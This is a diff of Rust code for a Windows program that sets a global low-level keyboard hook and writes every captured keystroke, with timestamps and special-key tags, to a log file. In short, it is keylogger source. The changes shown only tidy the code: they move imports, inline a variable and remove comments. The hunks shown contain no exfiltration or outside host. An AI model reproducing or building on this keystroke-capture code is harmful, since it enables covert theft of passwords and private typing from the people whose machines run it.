@@ -3,11 +3,10 @@ use std::io::Write;
 use std::sync::Mutex;
 use windows::Win32::UI::WindowsAndMessaging::{
     SetWindowsHookExW, CallNextHookEx, GetMessageW, TranslateMessage, DispatchMessageW,
-    WH_KEYBOARD_LL, KBDLLHOOKSTRUCT, MSG, WM_KEYDOWN, WM_SYSKEYDOWN, GetAsyncKeyState,
+    WH_KEYBOARD_LL, KBDLLHOOKSTRUCT, MSG, WM_KEYDOWN, WM_SYSKEYDOWN,
 };
+use windows::Win32::UI::Input::KeyboardAndMouse::GetAsyncKeyState;
 use windows::Win32::Foundation::{LPARAM, WPARAM, LRESULT, HINSTANCE};
-use windows::Win32::System::Threading::GetCurrentThreadId;
-use windows::core::PCWSTR;
 
 static LOG: Mutex<Option<std::fs::File>> = Mutex::new(None);
 
@@ -33,8 +32,7 @@ unsafe extern "system" fn hook_proc(code: i32, wparam: WPARAM, lparam: LPARAM) -
     if code >= 0 && (wparam.0 as u32 == WM_KEYDOWN || wparam.0 as u32 == WM_SYSKEYDOWN) {
         let kb = &*(lparam.0 as *const KBDLLHOOKSTRUCT);
         let vk = kb.vkCode;
-        let ch = vk_to_char(vk);
-        if let Some(c) = ch {
+        if let Some(c) = vk_to_char(vk) {
             if let Ok(mut g) = LOG.lock() {
                 if let Some(f) = g.as_mut() {
                     let ts = chrono::Local::now().format("%Y-%m-%d %H:%M:%S").to_string();
@@ -47,7 +45,6 @@ unsafe extern "system" fn hook_proc(code: i32, wparam: WPARAM, lparam: LPARAM) -
 }
 
 fn vk_to_char(vk: u32) -> Option<String> {
-    // спец-клавиши
     let special = match vk {
         0x08 => "[BKSP]", 0x09 => "[TAB]", 0x0D => "[ENTER]", 0x1B => "[ESC]",
         0x20 => " ", 0x25 => "[LEFT]", 0x26 => "[UP]", 0x27 => "[RIGHT]", 0x28 => "[DOWN]",
@@ -58,7 +55,7 @@ fn vk_to_char(vk: u32) -> Option<String> {
     if !special.is_empty() { return Some(special.into()); }
 
     unsafe {
-        let state = GetAsyncKeyState(0x10); // shift
+        let state = GetAsyncKeyState(0x10);
         let shift = (state.0 & 0x8000u16 as i16) != 0;
         let ch = match vk {
             0x30..=0x39 => ((vk - 0x30) as u8 + b'0') as char,
